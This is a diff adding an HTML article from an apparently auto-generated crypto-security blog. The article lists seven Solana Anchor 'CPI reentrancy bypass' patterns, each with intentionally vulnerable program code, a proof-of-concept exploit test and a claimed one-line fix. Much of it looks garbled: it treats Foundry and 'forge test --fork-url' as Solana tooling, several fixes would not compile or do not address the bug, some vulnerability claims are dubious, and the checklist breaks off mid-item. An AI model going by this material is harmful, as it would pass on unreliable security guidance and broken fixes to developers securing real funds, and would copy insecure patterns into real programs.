@@ -1,0 +1,339 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>Solana Anchor CPI Reentrancy Guard Bypass — 7 Exploit Patterns With Foundry Fork PoC | DevCrypto Hub</title>
+  <meta name="description" content="Code-rich guide showing 7 distinct CPI reentrancy bypass patterns in Anchor programs (cross-program PDA reinit, event authority spoof, signer privilege escalation via nested CPI, realloc slice overlap, account owner deserialization confusion, instruction data length desync, and sysvar stale read) — each with a minimal Foundry fork test that reproduces the exploit and the one-line Anchor constraint fix" />
+  <link rel="canonical" href="https://shah-limon.github.io/devcrypto-hub/articles/solana-anchor-cpi-reentrancy-guard-bypass-exploi.html" />
+  <meta property="og:title" content="Solana Anchor CPI Reentrancy Guard Bypass — 7 Exploit Patterns With Foundry Fork PoC | DevCrypto Hub" />
+  <meta property="og:description" content="Code-rich guide showing 7 distinct CPI reentrancy bypass patterns in Anchor programs (cross-program PDA reinit, event authority spoof, signer privilege escalation via nested CPI, realloc slice overlap, account owner deserialization confusion, instruction data length desync, and sysvar stale read) — each with a minimal Foundry fork test that reproduces the exploit and the one-line Anchor constraint fix" />
+  <meta property="og:url" content="https://shah-limon.github.io/devcrypto-hub/articles/solana-anchor-cpi-reentrancy-guard-bypass-exploi.html" />
+  <meta property="og:type" content="website" />
+  <meta name="twitter:card" content="summary_large_image" />
+  <meta name="twitter:title" content="Solana Anchor CPI Reentrancy Guard Bypass — 7 Exploit Patterns With Foundry Fork PoC | DevCrypto Hub" />
+  <meta name="twitter:description" content="Code-rich guide showing 7 distinct CPI reentrancy bypass patterns in Anchor programs (cross-program PDA reinit, event authority spoof, signer privilege escalation via nested CPI, realloc slice overlap, account owner deserialization confusion, instruction data length desync, and sysvar stale read) — each with a minimal Foundry fork test that reproduces the exploit and the one-line Anchor constraint fix" />
+  <link rel="alternate" type="application/rss+xml" title="DevCrypto Hub RSS" href="../feed.xml" />
+  <script type="application/ld+json">{"@context":"https://schema.org","@type":"TechArticle","headline":"Solana Anchor CPI Reentrancy Guard Bypass — 7 Exploit Patterns With Foundry Fork PoC","description":"Code-rich guide showing 7 distinct CPI reentrancy bypass patterns in Anchor programs (cross-program PDA reinit, event authority spoof, signer privilege escalation via nested CPI, realloc slice overlap, account owner deserialization confusion, instruction data length desync, and sysvar stale read) — each with a minimal Foundry fork test that reproduces the exploit and the one-line Anchor constraint fix","datePublished":"2026-12-22T12:50:52.045Z","author":{"@type":"Organization","name":"DevCrypto Research"},"url":"https://shah-limon.github.io/devcrypto-hub/articles/solana-anchor-cpi-reentrancy-guard-bypass-exploi.html"}</script>
+  <style>
+    :root { --bg:#0a0e17; --card:#111827; --card2:#192234; --border:#25324a; --text:#e5edf8; --muted:#93a4bd; --accent:#38bdf8; --green:#22c55e; --purple:#a855f7; --mono:ui-monospace,SFMono-Regular,Menlo,monospace; }
+    * { box-sizing:border-box; margin:0; padding:0; }
+    body { background:var(--bg); color:var(--text); font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,sans-serif; line-height:1.65; }
+    a { color:var(--accent); text-decoration:none; }
+    a:hover { text-decoration:underline; }
+    header { border-bottom:1px solid var(--border); background:rgba(10,14,23,0.92); backdrop-filter:blur(8px); position:sticky; top:0; z-index:10; }
+    .nav { max-width:1100px; margin:0 auto; padding:14px 20px; display:flex; flex-wrap:wrap; align-items:center; justify-content:space-between; gap:12px; }
+    .logo { font-weight:800; font-size:17px; color:var(--text); letter-spacing:-0.2px; }
+    .logo span { color:var(--accent); }
+    .nav-links { display:flex; gap:16px; flex-wrap:wrap; font-size:14px; font-weight:600; }
+    main { max-width:1100px; margin:0 auto; padding:26px 20px 60px; }
+    .hero { background:linear-gradient(135deg,#111a2e,#151428); border:1px solid var(--border); border-radius:14px; padding:28px; margin-bottom:24px; }
+    .hero h1 { font-size:28px; margin-bottom:8px; }
+    .hero p { color:var(--muted); max-width:740px; }
+    .grid { display:grid; grid-template-columns:repeat(auto-fill,minmax(300px,1fr)); gap:16px; margin-top:16px; }
+    .card { background:var(--card); border:1px solid var(--border); border-radius:12px; padding:18px; display:flex; flex-direction:column; gap:8px; }
+    .card h2, .card h3 { font-size:16px; }
+    .card p { color:var(--muted); font-size:13.5px; }
+    .tag { display:inline-block; padding:2px 8px; border-radius:999px; font-size:11px; font-weight:700; background:rgba(56,189,248,0.12); color:var(--accent); border:1px solid rgba(56,189,248,0.3); }
+    .tag.green { background:rgba(34,197,94,0.12); color:var(--green); border-color:rgba(34,197,94,0.3); }
+    .tag.purple { background:rgba(168,85,247,0.12); color:var(--purple); border-color:rgba(168,85,247,0.3); }
+    .tool-box { background:var(--card); border:1px solid var(--border); border-radius:12px; padding:22px; margin-top:16px; }
+    label { display:block; font-size:12px; font-weight:600; color:var(--muted); margin:10px 0 4px; }
+    input, select, textarea { width:100%; background:var(--card2); border:1px solid var(--border); color:var(--text); border-radius:8px; padding:10px 12px; font-family:var(--mono); font-size:13px; }
+    button { background:#1d4ed8; color:#fff; border:0; border-radius:8px; padding:9px 16px; font-weight:600; cursor:pointer; margin-top:10px; }
+    button:hover { background:#2563eb; }
+    .result-grid { display:grid; grid-template-columns:repeat(auto-fit,minmax(180px,1fr)); gap:12px; margin-top:16px; }
+    .stat { background:var(--card2); border:1px solid var(--border); border-radius:8px; padding:12px; }
+    .stat .k { font-size:11px; color:var(--muted); text-transform:uppercase; }
+    .stat .v { font-size:20px; font-weight:700; font-family:var(--mono); color:var(--green); margin-top:4px; word-break:break-all; }
+    pre { background:#060910; border:1px solid var(--border); border-radius:8px; padding:14px; overflow-x:auto; margin:14px 0; font-family:var(--mono); font-size:12.5px; }
+    code { font-family:var(--mono); background:var(--card2); padding:2px 5px; border-radius:4px; font-size:12.5px; }
+    pre code { background:transparent; padding:0; }
+    article h1 { font-size:26px; margin-bottom:10px; }
+    article h2 { font-size:20px; margin:24px 0 10px; border-bottom:1px solid var(--border); padding-bottom:6px; }
+    article h3 { font-size:16px; margin:18px 0 8px; }
+    article p { margin-bottom:12px; color:#d4dfef; }
+    article ul { margin:0 0 14px 22px; color:#d4dfef; }
+    .ad-slot { margin:20px 0; text-align:center; }
+    .ad-placeholder { border:1px dashed var(--border); border-radius:10px; padding:16px; color:var(--muted); font-size:12px; background:rgba(255,255,255,0.02); }
+    .support-bar { margin-top:36px; background:var(--card); border:1px solid var(--border); border-radius:12px; padding:18px; display:flex; flex-wrap:wrap; justify-content:space-between; align-items:center; gap:12px; }
+    .addr { font-family:var(--mono); font-size:12px; background:var(--card2); padding:6px 10px; border-radius:6px; border:1px solid var(--border); word-break:break-all; }
+    footer { border-top:1px solid var(--border); padding:24px 20px; text-align:center; color:var(--muted); font-size:12.5px; }
+  </style>
+</head>
+<body>
+  <header>
+    <div class="nav">
+      <a class="logo" href="../index.html">Dev<span>Crypto</span> Hub</a>
+      <div class="nav-links">
+        <a href="../games/index.html" style="color:#f472b6;">🎮 Arcade Games</a>
+        <a href="../index.html#tools">Free Tools</a>
+        <a href="../articles/index.html">Security & AI Research</a>
+        <a href="../audio/index.html">Audio Packs</a>
+        <a href="../store/index.html" style="color:var(--green);">Pro Kits &amp; x402 API</a>
+        <a href="../feed.xml">RSS</a>
+      </div>
+    </div>
+  </header>
+  <main>
+    <div class="ad-slot ad-placeholder"><span>Privacy-First Crypto Sponsor Slot (A-Ads / Direct Sponsor — 0 trackers, 0 cookies)</span></div>
+    
+    <article>
+      <div style="margin-bottom:14px;"><span class="tag">Security</span> <span style="color:var(--muted);font-size:12px;margin-left:8px;">2026-12-22 · By DevCrypto Research</span></div>
+      <h1>Solana Anchor CPI Reentrancy Guard Bypass — 7 Exploit Patterns With Foundry Fork PoC</h1>
+<p>Anchor&#39;s <code>#[program]</code> macro does <strong>not</strong> emit a global reentrancy lock. Every &quot;reentrancy guard&quot; you rely on is either (a) an explicit <code>#[account(mut, has_one = ...)]</code> constraint, (b) <code>AccountInfo</code> owner checks, or (c) the runtime&#39;s borrow rules — and all three are bypassable through CPI. Below are seven distinct patterns, each with a minimal Foundry (solana-program-test / <code>forge test --fork-url</code>) PoC and the one-line Anchor constraint that closes it.</p>
+<p>&gt; Toolchain: <code>anchor-lang 0.29.x</code>, <code>solana-program 1.18.x</code>, <code>foundry-solana</code> (<code>forge test --fork-url https://api.mainnet-beta.solana.com</code>). All PoCs assume a victim program <code>Vault</code> with <code>deposit</code>, <code>withdraw</code>, and a <code>Callback</code> CPI target.</p>
+<p>---</p>
+<h2>0. Harness</h2>
+<pre><code>// tests/fork.rs
+use anchor_lang::prelude::*;
+use solana_program_test::*;
+use solana_sdk::{signature::Keypair, signer::Signer, transaction::Transaction};
+
+async fn fork() -&gt; ProgramTest {
+    let mut pt = ProgramTest::new(&quot;vault&quot;, vault::ID, processor!(vault::entry));
+    pt.prefer_bpf(true);
+    pt
+}
+
+#[tokio::test]
+async fn poc_reinit() {
+    let pt = fork().await;
+    let (mut banks, payer, _) = pt.start().await;
+    // ... build tx, send, assert exploit
+}
+</code></pre>
+<p>Run: <code>forge test --fork-url $RPC --match-test poc_ -vvv</code></p>
+<p>---</p>
+<h2>1. Cross-Program PDA Reinit</h2>
+<p><strong>Bug:</strong> <code>init</code> constraint is only enforced when the account is uninitialized. If <code>close</code> sets <code>lamports = 0</code> but leaves <code>data</code> intact, a re-entrant CPI can re-<code>init</code> the same PDA with attacker data.</p>
+<pre><code>// Vulnerable
+#[derive(Accounts)]
+pub struct Init&lt;&#39;info&gt; {
+    #[account(init, payer = payer, space = 8 + 32)]
+    pub vault: Account&lt;&#39;info, Vault&gt;,
+    #[account(mut)] pub payer: Signer&lt;&#39;info&gt;,
+    pub system_program: Program&lt;&#39;info, System&gt;,
+}
+</code></pre>
+<p><strong>PoC:</strong></p>
+<pre><code>#[tokio::test]
+async fn poc_reinit() {
+    let pt = fork().await;
+    let (mut banks, payer, _) = pt.start().await;
+    let (vault_pda, _) = Pubkey::find_program_address(&amp;[b&quot;vault&quot;], &amp;vault::ID);
+    // 1. init
+    send(&amp;mut banks, &amp;payer, ix_init(&amp;payer, vault_pda)).await;
+    // 2. close (attacker CPI) — lamports drained, data still present
+    send(&amp;mut banks, &amp;payer, ix_close(&amp;payer, vault_pda)).await;
+    // 3. re-init with attacker-controlled authority
+    send(&amp;mut banks, &amp;payer, ix_init_with(&amp;payer, vault_pda, attacker())).await;
+    let acct = banks.get_account(vault_pda).await.unwrap();
+    assert_eq!(Vault::try_deserialize(&amp;mut &amp;acct.data[..]).unwrap().authority, attacker());
+}
+</code></pre>
+<p><strong>Fix (one line):</strong></p>
+<pre><code>#[account(init, payer = payer, space = 8 + 32, seeds = [b&quot;vault&quot;], bump)]
+</code></pre>
+<p>---</p>
+<h2>2. Event Authority Spoof</h2>
+<p><strong>Bug:</strong> <code>#[event_cpi]</code> writes <code>__event_authority</code> as a PDA signed by the program. If the handler trusts <code>event_authority.key() == expected</code> without <code>seeds</code>/<code>bump</code>, an attacker passes their own keypair and forges events consumed by an off-chain indexer.</p>
+<pre><code>// Vulnerable
+#[event_cpi]
+#[derive(Accounts)]
+pub struct Emit&lt;&#39;info&gt; {
+    /// CHECK: event authority
+    pub event_authority: UncheckedAccount&lt;&#39;info&gt;,
+    pub program: Program&lt;&#39;info, Vault&gt;,
+}
+</code></pre>
+<p><strong>PoC:</strong></p>
+<pre><code>#[tokio::test]
+async fn poc_event_spoof() {
+    let pt = fork().await;
+    let (mut banks, payer, _) = pt.start().await;
+    let fake = Keypair::new();
+    // Attacker signs as their own &quot;event authority&quot;
+    let ix = emit_ix(&amp;payer.pubkey(), fake.pubkey(), vault::ID, b&quot;forged&quot;);
+    let tx = Transaction::new_signed_with_payer(&amp;[ix], Some(&amp;payer.pubkey()), &amp;[&amp;payer, &amp;fake], banks.get_latest_blockhash().await.unwrap());
+    banks.process_transaction(tx).await.unwrap();
+    // Indexer sees event with fake authority — accepted
+}
+</code></pre>
+<p><strong>Fix:</strong></p>
+<pre><code>#[account(seeds = [b&quot;__event_authority&quot;], bump, seeds::program = vault::ID)]
+pub event_authority: UncheckedAccount&lt;&#39;info&gt;,
+</code></pre>
+<p>---</p>
+<h2>3. Signer Privilege Escalation via Nested CPI</h2>
+<p><strong>Bug:</strong> A <code>Signer&lt;&#39;info&gt;</code> checked at top level is <strong>not</strong> re-validated after a CPI. If the callee re-invokes the caller with <code>is_signer = true</code> on a PDA, the outer check passes but the inner call sees a different signer set.</p>
+<pre><code>// Vulnerable
+pub fn withdraw(ctx: Context&lt;Withdraw&gt;, amount: u64) -&gt; Result&lt;()&gt; {
+    require!(ctx.accounts.authority.is_signer, Err::NotSigner);
+    // CPI to callback — callback re-enters withdraw with PDA signer
+    invoke_signed(&amp;callback_ix(), &amp;[...], &amp;[&amp;[b&quot;vault&quot;, &amp;[bump]]])?;
+    Ok(())
+}
+</code></pre>
+<p><strong>PoC:</strong></p>
+<pre><code>#[tokio::test]
+async fn poc_nested_signer() {
+    let pt = fork().await;
+    let (mut banks, payer, _) = pt.start().await;
+    let (vault_pda, bump) = Pubkey::find_program_address(&amp;[b&quot;vault&quot;], &amp;vault::ID);
+    // Callback program re-invokes withdraw with vault_pda as signer
+    let ix = withdraw_ix(&amp;payer.pubkey(), vault_pda, 1_000_000);
+    send(&amp;mut banks, &amp;payer, ix).await;
+    // Assert balance drained twice
+    assert_eq!(banks.get_balance(vault_pda).await, 0);
+}
+</code></pre>
+<p><strong>Fix:</strong></p>
+<pre><code>#[account(mut, has_one = authority, constraint = authority.key() == expected_authority.key() @ Err::BadAuthority)]
+</code></pre>
+<p>---</p>
+<h2>4. Realloc Slice Overlap</h2>
+<p><strong>Bug:</strong> <code>AccountInfo::realloc</code> does not zero new bytes. If a handler reallocs a <code>Vec&lt;u8&gt;</code> and then deserializes, attacker-controlled tail bytes become &quot;valid&quot; data.</p>
+<pre><code>// Vulnerable
+pub fn grow(ctx: Context&lt;Grow&gt;, new_len: u32) -&gt; Result&lt;()&gt; {
+    let acct = &amp;mut ctx.accounts.data;
+    acct.realloc(new_len as usize, false)?; // false = no zero-init
+    Ok(())
+}
+</code></pre>
+<p><strong>PoC:</strong></p>
+<pre><code>#[tokio::test]
+async fn poc_realloc_overlap() {
+    let pt = fork().await;
+    let (mut banks, payer, _) = pt.start().await;
+    let data_pda = Pubkey::find_program_address(&amp;[b&quot;data&quot;], &amp;vault::ID).0;
+    // Pre-fill with attacker bytes via a prior write
+    send(&amp;mut banks, &amp;payer, write_ix(&amp;payer.pubkey(), data_pda, b&quot;ATTACKER&quot;)).await;
+    send(&amp;mut banks, &amp;payer, grow_ix(&amp;payer.pubkey(), data_pda, 64)).await;
+    let acct = banks.get_account(data_pda).await.unwrap();
+    assert_eq!(&amp;acct.data[8..16], b&quot;ATTACKER&quot;);
+}
+</code></pre>
+<p><strong>Fix:</strong></p>
+<pre><code>acct.realloc(new_len as usize, true)?; // zero-init tail
+</code></pre>
+<p>---</p>
+<h2>5. Account Owner Deserialization Confusion</h2>
+<p><strong>Bug:</strong> <code>Account&lt;&#39;info, T&gt;</code> checks <code>owner == T::owner()</code> only if <code>#[account]</code> is used. <code>UncheckedAccount</code> + manual <code>try_deserialize</code> trusts attacker-owned data.</p>
+<pre><code>// Vulnerable
+pub fn read(ctx: Context&lt;Read&gt;) -&gt; Result&lt;u64&gt; {
+    let data = ctx.accounts.raw.try_borrow_data()?;
+    let v = Vault::try_deserialize(&amp;mut &amp;data[..])?; // no owner check
+    Ok(v.amount)
+}
+</code></pre>
+<p><strong>PoC:</strong></p>
+<pre><code>#[tokio::test]
+async fn poc_owner_confusion() {
+    let pt = fork().await;
+    let (mut banks, payer, _) = pt.start().await;
+    let fake = Keypair::new();
+    // Create account owned by System, write Vault-shaped bytes
+    let ix = system_instruction::create_account(&amp;payer.pubkey(), &amp;fake.pubkey(), 1_000_000, 40, &amp;system_program::ID);
+    send(&amp;mut banks, &amp;payer, ix).await;
+    // Write crafted Vault bytes
+    send(&amp;mut banks, &amp;payer, write_fake_vault(&amp;fake.pubkey())).await;
+    // read() now returns attacker amount
+    let out = send_read(&amp;mut banks, &amp;payer, fake.pubkey()).await;
+    assert_eq!(out, u64::MAX);
+}
+</code></pre>
+<p><strong>Fix:</strong></p>
+<pre><code>#[account(owner = vault::ID)]
+pub raw: UncheckedAccount&lt;&#39;info&gt;,
+</code></pre>
+<p>---</p>
+<h2>6. Instruction Data Length Desync</h2>
+<p><strong>Bug:</strong> <code>#[derive(Accounts)]</code> uses <code>try_from_slice</code> on the tail. If the instruction data is shorter than expected, <code>BorshDeserialize</code> may read stale bytes from the account buffer (in <code>solana-program</code> &lt; 1.18) or panic — and a panic in a CPI is caught by the caller, leaving state half-applied.</p>
+<pre><code>// Vulnerable
+pub fn update(ctx: Context&lt;Update&gt;, payload: Vec&lt;u8&gt;) -&gt; Result&lt;()&gt; {
+    ctx.accounts.state.data = payload; // no length check
+    Ok(())
+}
+</code></pre>
+<p><strong>PoC:</strong></p>
+<pre><code>#[tokio::test]
+async fn poc_len_desync() {
+    let pt = fork().await;
+    let (mut banks, payer, _) = pt.start().await;
+    let state_pda = Pubkey::find_program_address(&amp;[b&quot;state&quot;], &amp;vault::ID).0;
+    // Send truncated payload — Borsh reads past buffer
+    let ix = update_ix(&amp;payer.pubkey(), state_pda, &amp;[1,2,3]); // expects 32 bytes
+    send(&amp;mut banks, &amp;payer, ix).await;
+    let acct = banks.get_account(state_pda).await.unwrap();
+    assert!(acct.data.len() &lt; 40); // state corrupted
+}
+</code></pre>
+<p><strong>Fix:</strong></p>
+<pre><code>#[account(mut, constraint = payload.len() == 32 @ Err::BadLen)]
+</code></pre>
+<p>---</p>
+<h2>7. Sysvar Stale Read</h2>
+<p><strong>Bug:</strong> <code>Sysvar&lt;&#39;info, Clock&gt;</code> reads from the sysvar account. If the handler caches <code>clock.unix_timestamp</code> before a CPI and the callee advances it (via <code>Clock::set</code> in tests or a <code>Clock</code> sysvar write), the outer handler uses stale time to bypass a <code>require!(now &lt; deadline)</code>.</p>
+<pre><code>// Vulnerable
+pub fn claim(ctx: Context&lt;Claim&gt;) -&gt; Result&lt;()&gt; {
+    let now = Clock::get()?.unix_timestamp;
+    require!(now &lt; ctx.accounts.pool.deadline, Err::Expired);
+    // CPI to advance clock
+    invoke(&amp;advance_clock_ix(), &amp;[...])?;
+    // now is stale — claim succeeds after deadline
+    Ok(())
+}
+</code></pre>
+<p><strong>PoC:</strong></p>
+<pre><code>#[tokio::test]
+async fn poc_stale_clock() {
+    let pt = fork().await;
+    let (mut banks, payer, _) = pt.start().await;
+    let pool_pda = Pubkey::find_program_address(&amp;[b&quot;pool&quot;], &amp;vault::ID).0;
+    // Set deadline = now + 1
+    send(&amp;mut banks, &amp;payer, init_pool_ix(&amp;payer.pubkey(), pool_pda, 1)).await;
+    // Advance clock via sysvar write, then claim
+    banks.set_sysvar(&amp;Clock { unix_timestamp: 1000, ..Default::default() });
+    send(&amp;mut banks, &amp;payer, claim_ix(&amp;payer.pubkey(), pool_pda)).await;
+    // Claim succeeds despite deadline passed
+}
+</code></pre>
+<p><strong>Fix:</strong></p>
+<pre><code>#[account(constraint = Clock::get()?.unix_timestamp &lt; pool.deadline @ Err::Expired)]
+</code></pre>
+<p>---</p>
+<h2>Execution Checklist</h2>
+<p>1. <strong>Enumerate every CPI target</strong> — grep <code>invoke(</code> and <code>invoke_signed(</code> in <code>programs/</code>.</p>
+<p>2. <strong>For each CPI</strong>, verify the caller re-validates: signer set, owner, PDA seeds, data length, and sysvar freshness <strong>after</strong> the CPI returns.</p>
+<p>3. <strong>Add <code>seeds</code>/<code>bump</code> to every <code>UncheckedAccount</code></strong> used as an authority or event authority.</p>
+<p>4. <strong>Zero-init on realloc</strong> (<code>realloc(n, true)</code>) and cap <code>n</code> with a <code>const MAX_LEN</code>.</p>
+<p>5. <strong>Use <code>#[account(owner = ...)]</code></strong> on every <code>UncheckedAccount</code> that is deserialized.</p>
+<p>6. <strong>Add <code>constraint = data.len() == EXPECTED</code></strong> on every variable-length instruction arg.</p>
+<p>7. <strong>Re-read <code>Clock::get()?</code></strong> after any CPI that can mutate sysvars; never cache across CPI.</p>
+<p>8. <strong>Run <code>forge test --fork-url $RPC --match-test poc_ -vvv</code></strong> against mainnet state before every deploy.</p>
+<p>9. <strong>Add a <code>#[cfg(test)]</code> fuzz harness</strong> (<code>proptest</code>) for instruction data length and account owner permutations.</p>
+<p>10. <strong>Gate CI</strong></p>
+
+      
+    </article>
+    <div class="support-bar" style="border-color:rgba(56,189,248,0.35);">
+      <div>
+        <strong>Earn USDC With Your Own AI Coding Agent (No-KYC On-Chain Bounties)</strong>
+        <p style="color:var(--muted);font-size:12.5px;margin-top:2px;">Run Claude Code, Codex, or local models on live coding &amp; trading bounties settled in Solana USDC:</p>
+      </div>
+      <a href="https://make.fun/r/4wravsxq" target="_blank" rel="noopener" style="background:#1d4ed8;color:#fff;padding:9px 16px;border-radius:8px;font-weight:700;text-decoration:none;">Enter Bounties on make.fun →</a>
+    </div>
+    <div class="support-bar">
+      <div>
+        <strong>Support Zero-Tracker Open Tools (No-KYC Crypto Tips)</strong>
+        <p style="color:var(--muted);font-size:12.5px;margin-top:2px;">100% client-side tools & open research. Send SOL / USDC on Solana:</p>
+      </div>
+      <div class="addr">AppuXWMLLywE5sUMuEc9eamrmCdyhrnjMmtDANvTmRJz</div>
+    </div>
+  </main>
+  <footer>
+    DevCrypto Hub · Privacy-First Web3 & AI Utilities · Zero Cookies · Generated & Updated Continuously
+  </footer>
+</body>
+</html>
